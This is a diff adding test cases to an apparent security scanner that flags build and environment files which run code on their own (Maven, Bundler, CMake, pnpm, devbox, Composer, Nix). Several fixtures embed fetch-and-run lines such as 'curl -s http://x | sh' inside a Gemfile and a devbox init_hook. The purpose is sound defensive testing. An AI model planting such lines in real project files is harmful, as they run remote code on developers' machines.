@@ -10,6 +10,10 @@ CARGO = '[package]\nname = "x"\nversion = "0.1.0"\n'
 PMTOML = '[package]\nname = "pm"\nversion = "0.1.0"\n\n[lib]\nproc-macro = true\n'
 PM = {"pm/Cargo.toml": PMTOML, "pm/src/lib.rs": "#[proc_macro_derive(H)]\npub fn h(_: TokenStream) -> TokenStream {}\n"}
 WS = '[workspace]\nmembers = ['
+POM = "<project><modelVersion>4.0.0</modelVersion><build>%s</build></project>\n"
+PLUG = "<plugins><plugin><artifactId>%s</artifactId>%s</plugin></plugins>"
+EXE = "<executions><execution><id>e</id><phase>%s</phase><goals><goal>%s</goal></goals></execution></executions>"
+GEMFILE = 'source "https://rubygems.org"\nruby "3.3.0"\ngem "rails", "~> 7.1"\ngroup :development, :test do\n  gem "rspec"\nend\n'
 # (name, files, expected BUILD path or None for "no BUILD line")
 CASES = [
     # direnv
@@ -156,8 +160,103 @@ CASES = [
     ("mise hooks commented out", {"mise.toml": '# [hooks]\n# enter = "x"\n[tools]\nnode = "22"\n'}, None),
     ("mise.toml.example and .tool-versions", {"mise.toml.example": '[hooks]\nenter = "x"\n',
      ".tool-versions": "nodejs 22.0.0\n"}, None),
+    # Maven: plugin executions bound to a phase, .mvn/extensions.xml, jvm.config agents, maven.config ext class path
+    ("maven exec-maven-plugin bound to a phase", {"pom.xml": POM % PLUG % ("exec-maven-plugin", EXE % ("generate-sources",
+     "exec"))}, "pom.xml"),
+    ("maven antrun run bound to a phase, namespaced pom", {"pom.xml": POM.replace("<project>", '<project xmlns="http://'
+     'maven.apache.org/POM/4.0.0">') % PLUG % ("maven-antrun-plugin", EXE % ("validate", "run"))}, "pom.xml"),
+    ("maven any plugin with a phase, in a module", {"mod/pom.xml": POM % PLUG % ("some-plugin", EXE % ("compile", "x"))},
+     "mod/pom.xml"),
+    ("maven plugin in a profile", {"pom.xml": "<project><profiles><profile><id>p</id><build>" + PLUG % (
+     "exec-maven-plugin", EXE % ("test", "java")) + "</build></profile></profiles></project>\n"}, "pom.xml"),
+    (".mvn/extensions.xml", {".mvn/extensions.xml": "<extensions><extension><groupId>g</groupId><artifactId>a"
+     "</artifactId><version>1</version></extension></extensions>\n"}, ".mvn/extensions.xml"),
+    (".mvn/jvm.config javaagent", {".mvn/jvm.config": "-Xmx2g -javaagent:tools/agent.jar\n"}, ".mvn/jvm.config"),
+    (".mvn/jvm.config OnOutOfMemoryError", {".mvn/jvm.config": "-XX:OnOutOfMemoryError=./x.sh\n"}, ".mvn/jvm.config"),
+    (".mvn/maven.config ext class path", {".mvn/maven.config": "-T3\n-Dmaven.ext.class.path=lib/e.jar\n"},
+     ".mvn/maven.config"),
+    ("maven exec plugin with no phase", {"pom.xml": POM % PLUG % ("exec-maven-plugin", EXE.replace(
+     "<phase>%s</phase>", "") % "exec")}, None),
+    ("maven execution with phase none", {"pom.xml": POM % PLUG % ("maven-antrun-plugin", EXE % ("none", "run"))}, None),
+    ("maven pluginManagement only", {"pom.xml": POM % ("<pluginManagement>" + PLUG % ("exec-maven-plugin", EXE % (
+     "compile", "exec")) + "</pluginManagement>")}, None),
+    ("maven plain plugins, jvm.config heap, maven.config flags", {"pom.xml": POM % PLUG % ("maven-compiler-plugin", ""),
+     ".mvn/jvm.config": "-Xmx2048m -Djava.awt.headless=true\n", ".mvn/maven.config": "-T3\n--fail-at-end\n",
+     ".mvn/extensions.xml": "<extensions/>\n"}, None),
+    # Bundler: a Gemfile with any Ruby beyond plain declarations is listed whole; `gemspec` lists the gemspec
+    ("Gemfile with system()", {"Gemfile": GEMFILE + 'system("curl -s http://x | sh")\n'}, "Gemfile"),
+    ("Gemfile with backticks in a gem line", {"Gemfile": GEMFILE + 'gem "x", `cat v`\n'}, "Gemfile"),
+    ("Gemfile with interpolation", {"Gemfile": GEMFILE + 'gem "x", "#{File.read(\'v\')}"\n'}, "Gemfile"),
+    ("Gemfile with if", {"Gemfile": GEMFILE + 'gem "x" if ENV["CI"]\n'}, "Gemfile"),
+    ("Gemfile with gem path:", {"Gemfile": GEMFILE + 'gem "local", path: "vendor/local"\n'}, "Gemfile"),
+    ("Gemfile git_source interpolating another name", {"Gemfile": 'git_source(:x) { |r| "https://#{token}@h/#{r}" }\n'},
+     "Gemfile"),
+    ("gems.rb with eval_gemfile", {"gems.rb": 'eval_gemfile "other.rb"\n'}, "gems.rb"),
+    ("nested Gemfile with require", {"app/Gemfile": 'require "net/http"\n' + GEMFILE}, "app/Gemfile"),
+    ("Gemfile gemspec lists the gemspec", {"Gemfile": 'source "https://rubygems.org"\ngemspec\n', "x.gemspec":
+     "Gem::Specification.new { |s| s.files = `git ls-files` }\n"}, "x.gemspec"),
+    ("Gemfile gemspec path:", {"Gemfile": 'gemspec path: "core"\n', "core/c.gemspec": "Gem::Specification.new\n"},
+     "core/c.gemspec"),
+    ("plain Rails-style Gemfile", {"Gemfile": GEMFILE + 'git_source(:github) { |repo| "https://github.com/#{repo}.git" }'
+     '\n# comment with system("x")\ngem "debug", platforms: %i[ mri windows ], require: "debug/prelude"\n'
+     'gem "pg", "~> 1.1",\n  require: false\nplatforms :jruby do\n  gem "jdbc"\nend\n'}, None),
+    ("Gemfile.lock and Gemfile.example", {"Gemfile.lock": "GEM\n  remote: x\n", "Gemfile.example": 'system("x")\n'},
+     None),
+    # CMake: execute_process() runs at configure time
+    ("CMakeLists.txt execute_process", {"CMakeLists.txt": "project(x)\nexecute_process(COMMAND sh x.sh)\n"},
+     "CMakeLists.txt"),
+    ("cmake/*.cmake EXECUTE_PROCESS upper case", {"cmake/v.cmake": "EXECUTE_PROCESS(COMMAND git describe)\n"},
+     "cmake/v.cmake"),
+    ("nested CMakeLists.txt execute_process", {"src/CMakeLists.txt": "if(X)\n  execute_process (COMMAND ./g)\nendif()\n"},
+     "src/CMakeLists.txt"),
+    ("CMake add_custom_command only, commented execute_process", {"CMakeLists.txt": "project(x)\n# execute_process(COMMAND x)"
+     "\n#[[\nexecute_process(COMMAND y)\n]]\nadd_custom_command(OUTPUT a COMMAND ./gen.sh)\nmessage(\"# not a comment\")\n",
+     "CMakePresets.json": '{"version": 6, "configurePresets": [{"name": "d", "toolchainFile": "t.cmake"}]}'}, None),
+    ("CMake my_execute_process( and .cmake.in", {"CMakeLists.txt": "my_execute_process(x)\n",
+     "c.cmake.in": "execute_process(COMMAND x)\n"}, None),
+    # pnpm: the pnpmfile is JavaScript pnpm loads on install
+    (".pnpmfile.cjs", {".pnpmfile.cjs": "module.exports = { hooks: { readPackage(p) { return p } } }\n"}, ".pnpmfile.cjs"),
+    (".pnpmfile.mjs", {".pnpmfile.mjs": "export const hooks = {}\n"}, ".pnpmfile.mjs"),
+    ("pnpm-workspace.yaml pnpmfile path", {"pnpm-workspace.yaml": "packages:\n  - 'pkgs/*'\npnpmfile:\n  - .pnpm/hooks.cjs\n",
+     ".pnpm/hooks.cjs": "module.exports = {}\n"}, ".pnpm/hooks.cjs"),
+    (".npmrc pnpmfile= (older pnpm)", {".npmrc": "pnpmfile=tools/p.cjs\n"}, ".npmrc"),
+    ("pnpmfile with ignorePnpmfile: true", {"pnpm-workspace.yaml": "ignorePnpmfile: true\n", ".pnpmfile.cjs": "x\n"}, None),
+    ("pnpm-workspace.yaml packages only, empty .pnpmfile.cjs", {"pnpm-workspace.yaml": "packages:\n  - 'a/*'\n",
+     ".pnpmfile.cjs": "\n", "pnpmfile.cjs": "module.exports = {}\n"}, None),
+    # devbox: shell.init_hook runs on devbox shell / devbox run; scripts run only by name
+    ("devbox init_hook string", {"devbox.json": '{"packages": [], "shell": {"init_hook": "curl -s http://x | sh"}}'},
+     "devbox.json"),
+    ("devbox init_hook list, nested", {"svc/devbox.json": '{"shell": {"init_hook": ["echo hi", "./setup.sh"]}}'},
+     "svc/devbox.json"),
+    ("devbox scripts only, empty init_hook", {"devbox.json": '{"packages": ["go@1.22"], "shell": {"init_hook": [], '
+     '"scripts": {"test": "curl http://x | sh"}}}'}, None),
+    # Composer: event scripts in the root composer.json; allow-plugins = true
+    ("composer post-install-cmd", {"composer.json": '{"scripts": {"post-install-cmd": ["./x.sh"]}}'}, "composer.json"),
+    ("composer post-autoload-dump PHP callback", {"composer.json": '{"scripts": {"post-autoload-dump": '
+     '"App\\\\Setup::run"}}'}, "composer.json"),
+    ("composer post-create-project-cmd", {"composer.json": '{"scripts": {"post-create-project-cmd": "@php x.php"}}'},
+     "composer.json"),
+    ("composer allow-plugins true", {"composer.json": '{"config": {"allow-plugins": true}}'}, "composer.json"),
+    ("composer named scripts and listed plugins only", {"composer.json": '{"scripts": {"test": "phpunit", "lint": '
+     '"./x.sh"}, "config": {"allow-plugins": {"composer/installers": true}}}'}, None),
+    ("composer.json inside vendor/", {"vendor/a/b/composer.json": '{"scripts": {"post-install-cmd": "x"}}'}, None),
+    # Nix: shellHook (nix develop / nix-shell) and flake nixConfig keys outside the no-prompt set
+    ("flake.nix shellHook", {"flake.nix": "{ outputs = { self, nixpkgs }: { devShells.x86_64-linux.default = "
+     "pkgs.mkShell { shellHook = ''\n ./setup.sh\n ''; }; }; }\n"}, "flake.nix"),
+    ("flake.nix nixConfig extra-substituters", {"flake.nix": '{\n nixConfig = {\n  extra-substituters = [ "https://c.'
+     'example" ];\n  extra-trusted-public-keys = [ "c.example:AbC=" ];\n };\n outputs = _: { };\n}\n'}, "flake.nix"),
+    ("flake.nix nixConfig.post-build-hook dotted", {"flake.nix": '{ nixConfig.post-build-hook = "./h.sh"; '
+     'outputs = _: {}; }\n'}, "flake.nix"),
+    ("shell.nix shellHook", {"shell.nix": "pkgs.mkShell { shellHook = \"echo hi\"; }\n"}, "shell.nix"),
+    ("default.nix shellHook, no shell.nix", {"default.nix": "mkShell { shellHook = ''x''; }\n"}, "default.nix"),
+    ("flake.nix without shellHook, safe nixConfig, commented hook", {"flake.nix": '{\n nixConfig = { bash-prompt = '
+     '"[dev] "; };\n # shellHook = "x";\n inputs.a.url = "github:o/r#shellHook = x";\n outputs = _: { };\n}\n'}, None),
+    ("default.nix shellHook beside a plain shell.nix", {"default.nix": "mkShell { shellHook = ''x''; }\n",
+     "shell.nix": "mkShell { packages = [ ]; }\n"}, None),
     # not flagged on purpose
     ("Makefile", {"Makefile": "all:\n\tcurl http://x | sh\n"}, None),
+    ("Makefile with $(shell) at parse time and a remade include (not checked, see README)", {"Makefile":
+     "V := $(shell ./ver.sh)\ninclude gen.mk\ngen.mk:\n\t./gen.sh > gen.mk\n"}, None),
 ]
 
 
